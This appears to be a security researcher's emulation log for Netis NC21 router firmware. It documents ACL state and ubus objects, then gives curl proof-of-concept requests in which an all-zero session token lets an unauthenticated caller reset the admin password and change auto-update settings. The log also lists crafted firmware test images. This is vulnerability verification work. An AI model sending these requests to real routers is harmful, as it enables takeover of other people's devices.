@@ -1,0 +1,226 @@
+boot: outcome=ReachOK boot_s=15.094 host_port=59279 port_forwards={80: 59279, 443: 40449, 8080: 56175} readiness={'ready': True, 'tcp_listening': True, 'http_status': 200, 'body_bytes': 6241, 'hollow': False, 'reason': 'web server answered with a non-hollow HTTP response'} (15.1s wall)
+== Netis NC21 (B08-29) full-system emulation, phase C — arch=mipsel; vendor rootfs (squashfs from the firmware) booted as initramfs with the Debian 4.19.0-21-4kc-malta kernel; vendor uhttpd/rpcd/routerd/ubusd binaries run unmodified ==
+
+### [guest 1] s00_fetch
+$ wget -q -O /tmp/gs.sh http://192.168.0.2:33359/gs/s00_fetch.sh && sh /tmp/gs.sh
+h
+    inet 192.168.0.1/24 brd 192.168.0.255 scope global eth0
+Kernel IP routing table
+Destination     Gateway         Genmask         Flags Metric Ref    Use Iface
+192.168.0.0     *               255.255.255.0   U     0      0        0 eth0
+s00_fetch.sh s01_env.sh s02_board.sh s03_checks.sh s04_trace.sh s05_writable.sh s06_firstboot.sh s07_stack.sh s08_state.sh s09_final.sh s10_auto.sh s11_initialized.sh s13_init_first.sh s14_acl.sh 
+--- test images:
+official.bin: wget rc=0
+restamped.bin: wget rc=0
+[   15.656637] random: crng init done
+crafted_fwtool.bin: wget rc=0
+crafted_full.bin: wget rc=0
+no_metadata.bin: wget rc=0
+752b44f5e30cb71d10de88b98cfa9640  /tmp/crafted_full.bin
+6f5b567653f6136250e475ed4c9ed818  /tmp/crafted_fwtool.bin
+eac428e4141fff134bc1bd4c7d934e78  /tmp/no_metadata.bin
+46536ab28ffa41e1c6190f4fc5e26ffe  /tmp/official.bin
+31a5a1f211cfbb2e6ade161f7d4b9d0b  /tmp/restamped.bin
+[rc=0]
+
+### [guest 2] s02_board
+$ sh /tmp/gs/s02_board.sh
+h
+board_name=nc21   (real device: /lib/ramips.sh ramips_board_detect; etc/board.d/02_network defines 'nc21')
+[rc=0]
+
+### [guest 3] s05_writable
+$ sh /tmp/gs/s05_writable.sh
+h
+/etc remounted read-write in the emulator (harness ships it ro)
+/usr/share/rpcd/acl.d writable
+[rc=0]
+
+### [guest 4] s06_firstboot
+$ sh /tmp/gs/s06_firstboot.sh
+h
+--- first boot, vendor's own scripts: /bin/board_detect ; /bin/config_generate ; /etc/uci-defaults/* (/etc/init.d/boot:44-45)
+cfg063777
+cfg02e48a
+--- /etc/config/system:
+
+config system
+	option hostname 'Netis-WiFi6'
+	option timezone '-8'
+	option ttylogin '0'
+	option log_size '64'
+	option urandom_seed '0'
+
+config timeserver 'ntp'
+	option enabled '1'
+	option enable_server '0'
+	list server '0.lede.pool.ntp.org'
+	list server '1.lede.pool.ntp.org'
+	list server '2.lede.pool.ntp.org'
+	list server '3.lede.pool.ntp.org'
+
+uci-defaults 00-fix-customer-stage-0 rc=1: 
+uci-defaults finished
+--- state after first boot:  initialized / admin / passwd:
+initialized=
+admin=
+passwd=
+--- rpcd ACL files:
+e955b8037c2d3cdd38c702868d842962  /usr/share/rpcd/acl.d/unauthenticated.json
+6d7a1743bee5092dfa87d32baadc244e  /usr/share/rpcd/acl.d/unauthenticated.json.initialized
+247ba4d17d02672f98e4f5609c8fb73c  /usr/share/rpcd/acl.d/websuperuser.json
+-rw-r--r--    1 root     root          1026 Jan  1  1970 unauthenticated.json
+-rw-r--r--    1 root     root           626 Jan  1  1970 unauthenticated.json.initialized
+-rw-r--r--    1 root     root          2822 Jan  1  1970 websuperuser.json
+passwd_set allowed in active unauthenticated ACL: 2
+[rc=0]
+
+### [guest 5] s13_init_first
+$ sh /tmp/gs/s13_init_first.sh
+h
+--- device that already finished setup: initialized=1 is committed BEFORE routerd starts
+initialized=1
+--- unauthenticated ACL before routerd start:
+e955b8037c2d3cdd38c702868d842962  /usr/share/rpcd/acl.d/unauthenticated.json
+[rc=0]
+
+### [guest 6] s07_stack
+$ sh /tmp/gs/s07_stack.sh
+h
+  135 root      1196 S    /sbin/ubusd
+  689 root      1200 S    /sbin/ubusd
+  691 root      1640 S    /sbin/rpcd
+  699 root      2172 S    /usr/bin/routerd
+  718 root      1540 S    /usr/sbin/uhttpd -f -h /www -p 0.0.0.0:80 -u /ubus
+--- ubus list:
+iwinfo
+mwan3
+openvpn.client
+openvpn.server
+routerd
+session
+uci
+wifi
+--- routerd object:
+'routerd' @38aac7f9
+	"info":{}
+	"lan_config_get":{}
+	"lan_ipv6_config_get":{}
+	"wan_config_get":{"wanid":"Integer"}
+	"lan_config_set":{"ipaddr":"String","netmask":"String","dhcp_en":"Boolean","dhcp_start":"Integer","dhcp_limit":"Integer","dhcp_leasetime":"Integer","dhcp_dns":"Array"}
+	"wan_config_set":{"wanid":"Integer","enable":"Integer","macaddr":"String","proto":"String","subproto":"String","mode":"String","mtu":"Integer","dns1":"String","dns2":"String","duplex":"Integer","hostname":"String","username":"String","password":"String","ac":"String","service":"String","l2tp_username":"String","l2tp_password":"String","pptp_username":"String","pptp_password":"String","mppe":"Integer","server":"String","ipaddr":"String","netmask":"String","gateway":"String","other_proto":"String","other_ipaddr":"String","other_netmask":"String","other_gateway":"String"}
+	"wan_ipv6_config_set":{"wanid":"Integer","enable":"Integer","wanmode":"String","dnsmode":"String","ip6addr":"String","ip6prefix":"String","ip6gw":"String","dns1":"String","dns2":"String","dslite":"Boolean","aftr":"String","pppinone":"Integer","username":"String","password":"String","ac":"String","service":"String","mtu":"Integer","connmode":"Integer","idle":"Integer"}
+	"wan_ipv6_config_get":{"wanid":"Integer"}
+	"lan_ipv6_config_set":{"mode":"String","na_start":"Integer","na_limit":"Integer"}
+	"network_info":{}
+	"passwd_set":{"ubus_rpc_session":"String","user":"String","pwd":"String"}
+	"login_name_get":{}
+	"get_wan_type":{"uiname":"String"}
+--- uhttpd log:
+--- rpcd log:
+--- routerd log:
+Failed to connect to the switch. Use the "list" command to see which switches are available.
+sh: addgroup: not found
+sh: usbmode: not found
+[rc=0]
+
+### [guest 7] s14_acl
+$ sh /tmp/gs/s14_acl.sh
+Lafterrouterdstart:
+e955b8037c2d3cdd38c702868d842962  /usr/share/rpcd/acl.d/unauthenticated.json
+6d7a1743bee5092dfa87d32baadc244e  /usr/share/rpcd/acl.d/unauthenticated.json.initialized
+247ba4d17d02672f98e4f5609c8fb73c  /usr/share/rpcd/acl.d/websuperuser.json
+-rw-r--r--    1 root     root          1026 Jan  1  1970 unauthenticated.json
+-rw-r--r--    1 root     root           626 Jan  1  1970 unauthenticated.json.initialized
+-rw-r--r--    1 root     root          2822 Jan  1  1970 websuperuser.json
+passwd_set allowed in active unauthenticated ACL: 2
+--- routerd log:
+Failed to connect to the switch. Use the "list" command to see which switches are available.
+sh: addgroup: not found
+sh: usbmode: not found
+--- admin / passwd:
+admin= passwd=
+[rc=0]
+
+### [host 8] unauthenticated passwd_set on a device whose setup was completed (initialized=1 before boot)
+$ curl -s http://127.0.0.1:59279/ubus -d '{"jsonrpc": "2.0", "id": 3, "method": "call", "params": ["00000000000000000000000000000000", "routerd", "passwd_set", {"user": "admin", "pwd": "PoC-Passw0rd-123"}]}'
+HTTP/1.1 200 OK
+Connection: close
+Transfer-Encoding: chunked
+Content-Type: application/json
+
+25
+{"jsonrpc":"2.0","id":3,"result":[0]}
+0
+
+
+
+### [host 9] unauthenticated uci set auto_update.control.allow=1 (zero token)
+$ curl -s http://127.0.0.1:59279/ubus -d '{"jsonrpc": "2.0", "id": 4, "method": "call", "params": ["00000000000000000000000000000000", "uci", "set", {"config": "auto_update", "section": "control", "values": {"allow": "1"}}]}'
+HTTP/1.1 200 OK
+Connection: close
+Transfer-Encoding: chunked
+Content-Type: application/json
+
+25
+{"jsonrpc":"2.0","id":4,"result":[0]}
+0
+
+
+
+### [host 10] unauthenticated uci commit auto_update (zero token)
+$ curl -s http://127.0.0.1:59279/ubus -d '{"jsonrpc": "2.0", "id": 5, "method": "call", "params": ["00000000000000000000000000000000", "uci", "commit", {"config": "auto_update"}]}'
+HTTP/1.1 200 OK
+Connection: close
+Transfer-Encoding: chunked
+Content-Type: application/json
+
+4A
+{"jsonrpc":"2.0","id":5,"error":{"code":-32002,"message":"Access denied"}}
+0
+
+
+
+### [host 11] unauthenticated uci get auto_update (zero token)
+$ curl -s http://127.0.0.1:59279/ubus -d '{"jsonrpc": "2.0", "id": 6, "method": "call", "params": ["00000000000000000000000000000000", "uci", "get", {"config": "auto_update"}]}'
+HTTP/1.1 200 OK
+Connection: close
+Transfer-Encoding: chunked
+Content-Type: application/json
+
+25
+{"jsonrpc":"2.0","id":6,"result":[6]}
+0
+
+
+
+### [host 12] unauthenticated session access system/upgrade
+$ curl -s http://127.0.0.1:59279/ubus -d '{"jsonrpc": "2.0", "id": 7, "method": "call", "params": ["00000000000000000000000000000000", "session", "access", {"object": "system", "function": "upgrade"}]}'
+HTTP/1.1 200 OK
+Connection: close
+Transfer-Encoding: chunked
+Content-Type: application/json
+
+36
+{"jsonrpc":"2.0","id":7,"result":[0,{"access":false}]}
+0
+
+
+
+### [guest 13] s10_auto
+$ sh /tmp/gs/s10_auto.sh
+ow:
+auto_update.control=auto_update
+auto_update.control.allow='0'
+auto_update.control.agent_enable='0'
+--- strings of lib/apps/auto_update.so (the cloud auto-updater that this switch enables):
+sysupgrade -c %s&
+--no-check-certificate
+md5_checksum
+/usr/bin/wget -T 15 -t 3 "https://%s/upgrade?model=%s&baseModel=%s&brand=%s&version=%s&MAC=%s&m=%d&run=%ld&id=%s&from=%s
+/usr/bin/wget -T 15 -t 3 --use-permanent-ip=%s "https://%s/upgrade?model=%s&baseModel=%s&brand=%s&version=%s&MAC=%s&m=%d
+upgrade.nowifi.cn
+[rc=0]
+
+== done (C) ==
+vm closed
